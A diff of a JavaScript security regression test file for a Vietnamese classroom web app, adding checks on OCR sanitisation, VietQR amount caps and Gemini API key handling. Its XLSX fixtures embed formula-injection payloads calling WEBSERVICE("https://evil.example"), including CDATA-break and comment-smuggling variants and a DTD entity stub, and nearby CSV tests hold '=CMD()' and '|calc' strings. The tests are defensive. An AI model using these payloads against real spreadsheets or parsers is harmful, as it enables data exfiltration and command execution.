@@ -6,11 +6,12 @@ import { renderStandardCard, renderWeekendMonochrome } from '../src/core/card-re
 import { renderKawaiiCard, tokenizeHighlightedLine } from '../src/core/chibi-renderer.js';
 import { renderGridScheduleCard } from '../src/core/chibi-special.js';
 import { renderWeekendKawaiiCard, tokenizeWkLine } from '../src/core/chibi-weekend.js';
-import { isCloudOcrOptedIn, parseImageDataUrl } from '../src/core/doc-media-ingest.js';
+import { dmSanitizeOcrText, isCloudOcrOptedIn, parseImageDataUrl } from '../src/core/doc-media-ingest.js';
 import { patchXlsxCellsInPlace, readZipEntries, writeZipEntries } from '../src/core/ooxml-zip.js';
 import { isAbsentOnDate, migrateRosterState, setEffectiveAbsentDays, toggleAttendanceOnDate } from '../src/core/roster-db.js';
 import { formatCsvWithBom } from '../src/core/safe-dom.js';
 import { parseOoxmlWorkbook } from '../src/core/sheet-parser.js';
+import { buildVietQrPayload } from '../src/core/vietqr-emv.js';
 import { applyExtraBackupPayload, buildExtraBackupPayload } from '../src/plugins/06-extra-class/extra-cards.js';
 import { applyHomeroomBackupPayload, buildHomeroomBackupPayload } from '../src/plugins/07-settings/actions.js';
 import { checkRateLimit, handleFeedbackRequest, handleSmartOcrRequest, normalizeRateKeyIp } from '../src/worker/index.mjs';
@@ -37,7 +38,7 @@ assert.ok(wranglerCfg.includes('"workers_dev": false') && wranglerCfg.includes('
 
 // 2. [F-3f6ee4677b, P2/F-3cbc42fc24, P3/F-1c9b3be4ec] SW Cache v7.1.2 Normalization & Verified SHA-384 SRI Hashes
 const swCode = fs.readFileSync('public/sw.js', 'utf8');
-assert.ok(swCode.includes("CACHE_NAME = 'edu-minhtilab-v7.1.4'"));
+assert.ok(swCode.includes("CACHE_NAME = 'edu-minhtilab-v7.1.5'"));
 assert.ok(!swCode.includes('cdn.jsdelivr.net') && swCode.includes('const cleanKey = `${url.origin}${url.pathname}`') && swCode.includes('MAX_DYNAMIC_ENTRIES'));
 for (const [file, hashPrefix] of [
   ['src/core/doc-media-ingest.js', 'sha384-/1qUCSGwTur9vjf/z9lmu/'],
@@ -45,8 +46,9 @@ for (const [file, hashPrefix] of [
   ['src/core/doc-media-ingest.js', 'sha384-GJqSu7vueQ9qN0E9yLPb3W'],
   ['src/core/doc-media-ingest.js', 'sha384-zxn+VqofFzXpH99dUb3fa4'],
   ['src/core/doc-media-ingest.js', 'sha384-/g/sRSh93g4aI/29sRO3yr'],
+  ['src/core/doc-media-ingest.js', 'sha384-Q7Vbi1aego5keHb+cBd+Sd2r'],
   ['src/core/ooxml-zip.js', 'sha384-rNlaE5fs9dGIjmxWDALQh/'],
-  ['src/core/sheet-parser.js', 'sha384-vtjasyidUo0kW94K5MXDXn'],
+  ['src/core/sheet-parser.js', 'sha384-EnyY0/GSHQGSxSgMwaIPzSES'],
 ]) assert.ok(fs.readFileSync(file, 'utf8').includes(hashPrefix), `Missing SRI ${hashPrefix} in ${file}`);
 
 // 3. [F-490073f57b] Default 0% Cloud OCR Upload Without Explicit Teacher Opt-In
@@ -164,6 +166,31 @@ assert.equal(normalizeRateKeyIp('2402:800:61c4:9999::1'), '2402:0800:61c4::/48')
   await assert.rejects(() => patchXlsxCellsInPlace(macroCtXlsx, 'xl/worksheets/sheet1.xml', []), /UNSAFE_XLSX_ACTIVE_CONTENT/);
   const tableCdataXlsx = await writeZipEntries(new Map([['xl/tables/table1.xml', '<table><tableColumns><tableColumn><calculatedColumnFormula><![CDATA[WEBSERVICE("https://evil.example")]]></calculatedColumnFormula></tableColumn></tableColumns></table>'], ['xl/worksheets/sheet1.xml', '<worksheet><sheetData/></worksheet>']]));
   await assert.rejects(() => patchXlsxCellsInPlace(tableCdataXlsx, 'xl/worksheets/sheet1.xml', []), /UNSAFE_XLSX_EXTERNAL_FORMULA/);
+  const cdataBreakXlsx = await writeZipEntries(new Map([['xl/worksheets/sheet1.xml', '<worksheet><sheetData><row r="1"><c r="A1"><f><![CDATA[IF(FALSE,"</f>",WEBSERVICE("https://evil.example"))]]></f></c></row></sheetData></worksheet>']]));
+  await assert.rejects(() => patchXlsxCellsInPlace(cdataBreakXlsx, 'xl/worksheets/sheet1.xml', []), /UNSAFE_XLSX_EXTERNAL_FORMULA/);
+  const commentCdataXlsx = await writeZipEntries(new Map([['xl/worksheets/sheet1.xml', '<worksheet><!-- <![CDATA[ --><sheetData><row r="1"><c r="A1"><f>WEBSERVICE("https://evil.example")</f></c></row></sheetData></worksheet>']]));
+  await assert.rejects(() => patchXlsxCellsInPlace(commentCdataXlsx, 'xl/worksheets/sheet1.xml', []), /UNSAFE_XLSX_EXTERNAL_FORMULA/);
+  const xmlsExtXlsx = await writeZipEntries(new Map([['[Content_Types].xml', '<Types><Override PartName="/xl/worksheets/sheet2.xmls" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml"/></Types>'], ['xl/worksheets/sheet1.xml', '<worksheet><sheetData/></worksheet>'], ['xl/worksheets/sheet2.xmls', '<worksheet><sheetData/></worksheet>']]));
+  await assert.rejects(() => patchXlsxCellsInPlace(xmlsExtXlsx, 'xl/worksheets/sheet1.xml', []), /UNSAFE_XLSX_ACTIVE_CONTENT/);
+  const dtdBombXlsx = await writeZipEntries(new Map([['xl/worksheets/sheet1.xml', '<!DOCTYPE lolz [<!ENTITY lol "lol">]><worksheet><sheetData/></worksheet>']]));
+  await assert.rejects(() => patchXlsxCellsInPlace(dtdBombXlsx, 'xl/worksheets/sheet1.xml', []), /UNSAFE_XLSX_DTD/);
+}
+
+// 10. [CF-02, CF-03 & v7.1.5 Hardening] Worker Header Auth, BiDi Stripping, EMVCo 13-Digit Cap & Strict CSP
+assert.equal(fs.readFileSync('public/_headers', 'utf8').includes('tessdata.projectnaptha.com'), false);
+assert.equal(dmSanitizeOcrText('Bé \u202EAn\x00\u2066 Ngoan'), 'Bé An Ngoan');
+assert.equal(buildVietQrPayload({ bankCode: 'VCB', account: '0011009988', amount: 99_999_999_999_999 }).amount, 9_999_999_999_999);
+{
+  let seenUrl = '', seenKey = '';
+  const ocrOk = await handleSmartOcrRequest(
+    new Request('https://edu.minhtilab.com/api/smart-ocr', { method: 'POST', headers: { Origin: 'https://edu.minhtilab.com', 'CF-Connecting-IP': '8.8.4.4' }, body: JSON.stringify({ imageDataUrl: 'data:image/png;base64,iVBORw0KGgo=' }) }),
+    { GEMINI_API_KEY: 'secret_k' },
+    async (u, opts) => { seenUrl = u; seenKey = opts?.headers?.['x-goog-api-key'] || ''; return new Response(JSON.stringify({ candidates: [{ content: { parts: [{ text: '{"grid":[["Bé \u202EAn"]],"lines":["Bài \u20661"]}' }] } }] }), { status: 200 }); }
+  );
+  const ocrData = await ocrOk.json();
+  assert.equal(seenUrl.includes('key='), false);
+  assert.equal(seenKey, 'secret_k');
+  assert.equal(ocrData.grid[0][0], 'Bé An');
 }
 
 // 9. [F-021ac24f49, F-ac6fc0a49e] Single-Line Multi-Locale CSV Formula Guard (incl. ;"=) & Secret-Gated IndexNow Key
@@ -172,4 +199,4 @@ assert.ok(csvOut.includes(`"Nguyễn Văn A;'=CMD()"`) && csvOut.includes(`"Em n
 assert.ok(csvOut.includes(`"' =WEBSERVICE(B2)"`) && csvOut.includes(`"'+SUM(1,2)"`) && csvOut.includes(`"'|calc"`));
 assert.equal(fs.readFileSync('scripts/generate-geo.mjs', 'utf8').includes('minhtilab-edu-indexnow-2026'), false);
 
-console.log('ALL V7.1.2 SECURITY HARDENING REGRESSION TESTS (20 FINDINGS + 3 PRIMITIVES + WORKER HEADERS) PASSED!');
+console.log('ALL V7.1.5 SECURITY HARDENING REGRESSION TESTS (23 FINDINGS + CF-01..03 + WORKER/SRI/EMVCO) PASSED!');
